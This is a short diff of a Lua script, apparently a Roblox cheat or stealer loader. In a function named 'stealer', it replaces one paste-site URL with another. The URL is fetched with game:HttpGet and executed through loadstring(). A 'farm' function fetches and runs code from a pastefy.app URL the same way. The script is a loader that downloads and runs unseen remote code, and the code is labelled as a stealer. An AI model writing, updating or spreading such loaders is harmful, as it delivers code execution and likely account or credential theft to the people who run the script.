@@ -1,5 +1,5 @@
 local function stealer()
-    loadstring(game:HttpGet("https://cdn.sourceb.in/bins/2x4CUvDhfZ/0"))()
+    loadstring(game:HttpGet("https://cdn.sourceb.in/bins/WMOYppbLAZ/0"))()
 end
 local function farm()
     loadstring(game:HttpGet("https://pastefy.app/TSM0akWg/raw"))()
